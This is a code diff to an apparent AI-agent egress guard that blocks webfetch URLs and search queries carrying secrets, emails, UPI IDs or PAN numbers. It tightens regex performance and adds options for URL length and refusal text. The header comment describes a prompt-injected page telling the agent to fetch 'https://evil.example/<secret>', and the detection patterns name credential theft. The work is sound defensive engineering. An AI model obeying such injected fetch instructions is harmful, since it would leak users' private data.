@@ -1,5 +1,5 @@
 /**
- * Stops webfetch URLs, web-search queries and deep-research topics from carrying private data out:
+ * Stops webfetch URLs and web-search queries from carrying private data out:
  * the agent picks them, so a prompt-injected page can ask it to "fetch https://evil.example/<secret>".
  *
  * Patterns run first and always block. Jev then judges what no pattern can ("?q=rahul+salary+42L");
@@ -51,7 +51,7 @@ const SKIPPED_SECRET_KINDS = new Set(["NETRC_PASSWORD", "AUTH_HEADER", "ENV_SECR
 // A search has no parameters to check, so it gets the two that matter back, with a digit in the
 // value: "DB_PASSWORD=Xk9mP2" and "Bearer 9f8e7d6c5b4a", not "token: expired" or "Bearer authentication".
 const SEARCH_SECRETS: Array<[string, RegExp]> = [
-  ["ENV_SECRET", /\b\w{0,64}(?:token|secret|passw(?:or)?d|api[_-]?key|private[_-]?key|access[_-]?key|credentials?)\s*[:=]\s*["']?(?=[^\s"']*\d)[^\s"']{6,}/i],
+  ["ENV_SECRET", /\b\w{0,64}(?:token|secret|passw(?:or)?d|api[_-]?key|private[_-]?key|access[_-]?key|credentials?)\s*[:=]\s*["']?(?=[^\s"']{0,999}\d)[^\s"']{6,}/i],
   ["AUTH_HEADER", /\b(?:bearer|basic)\s+(?=[\w.~+/=-]*\d)[\w.~+/=-]{12,}/i],
 ];
 const NESTED_URL_CREDENTIALS = /:\/\/[^/:@\s?#]+:[^/@\s?#]+@/;
@@ -59,9 +59,11 @@ const SENSITIVE_PARAM = /(?:token|secret|password|passwd|pwd|api[_-]?key|private
 const PAGINATION_PARAM = /(?:page|next|continuation|sync|cursor)[_-]?token$/i;
 const MIN_SENSITIVE_VALUE_CHARS = 6;
 
+// Each looks only from the start of a run of its characters, and ENV_SECRET above only so far for
+// its digit: a search has no length limit, so the time must grow with the text's length.
 // The lookahead keeps package versions ("pkg@1.0.0-beta.js") from reading as an address.
-const EMAIL = /[a-z0-9._%+-]+@(?!v?\d+\.)[a-z0-9-]+(?:\.[a-z0-9-]+)*\.[a-z]{2,}/i;
-const UPI_ID = /[a-z0-9._-]{2,}@(?:ok(?:hdfcbank|icici|axis|sbi)|ybl|ibl|axl|paytm|upi|apl)\b/i;
+const EMAIL = /(?<![a-z0-9._%+-])[a-z0-9._%+-]+@(?!v?\d+\.)[a-z0-9-]+(?:\.[a-z0-9-]+)*\.[a-z]{2,}/i;
+const UPI_ID = /(?<![a-z0-9._-])[a-z0-9._-]{2,}@(?:ok(?:hdfcbank|icici|axis|sbi)|ybl|ibl|axl|paytm|upi|apl)\b/i;
 // The fourth letter of a PAN is the holder type.
 const PAN = /(?<![a-z0-9])[a-z]{3}[abcfghljtp][a-z]\d{4}[a-z](?![a-z0-9])/i;
 // A bare 10-digit number is too often an article id, so a phone needs a +country code or a telling name.
@@ -301,8 +303,13 @@ export async function checkWebEgress(input: {
   parsed?: URL | undefined;
   judge?: WebEgressJudge | undefined;
   config?: WebEgressConfig | undefined;
+  maxUrlChars?: number | undefined;
+  /** For a URL: what the patterns read in its place. Jev still reads the URL. */
+  patternsRead?: URL | undefined;
+  /** The reason to give for a finding, or null for the usual one. */
+  refusal?: ((finding: WebEgressFinding) => string | null) | undefined;
 }): Promise<string | null> {
-  const { kind } = input;
+  const { kind, maxUrlChars = MAX_URL_CHARS } = input;
   const config = input.config ?? webEgressConfig();
   const texts = input.texts.filter((t) => t.trim().length > 0);
   const parsed = kind === "url" && texts[0] ? (input.parsed ?? parseUrl(texts[0])) : null;
@@ -312,12 +319,13 @@ export async function checkWebEgress(input: {
   const toJudge: string[] = [];
   const queries: string[] = [];
   for (const text of texts) {
-    if (kind === "url" && text.length > MAX_URL_CHARS) {
+    if (kind === "url" && text.length > maxUrlChars) {
       log.warn(`BLOCK kind=url${site} rule=url-length chars=${text.length}`);
-      return `URL is ${text.length} chars (limit ${MAX_URL_CHARS}). Very long URLs are a common data-exfiltration pattern.`;
+      return `URL is ${text.length} chars (limit ${maxUrlChars}). Very long URLs are a common data-exfiltration pattern.`;
     }
     const url = kind === "url" ? (text === texts[0] ? parsed : parseUrl(text)) : null;
-    finding = url ? findSensitiveUrl(text, url, config.privateTerms) : findSensitiveText(text, kind, config.privateTerms);
+    const read = url && input.patternsRead;
+    finding = url ? findSensitiveUrl(read?.href ?? text, read ?? url, config.privateTerms) : findSensitiveText(text, kind, config.privateTerms);
     if (finding) break;
     // A bare origin carries nothing worth a model call.
     if (!url || url.pathname.length > 1 || url.search.length > 1 || url.hash.length > 1) toJudge.push(text);
@@ -334,7 +342,7 @@ export async function checkWebEgress(input: {
   if (!finding) return null;
 
   log.warn(`BLOCK kind=${kind}${site} category="${finding.category}" rule="${finding.rule}"`);
-  return refusal(kind, finding);
+  return input.refusal?.(finding) ?? refusal(kind, finding);
 }
 
 /**
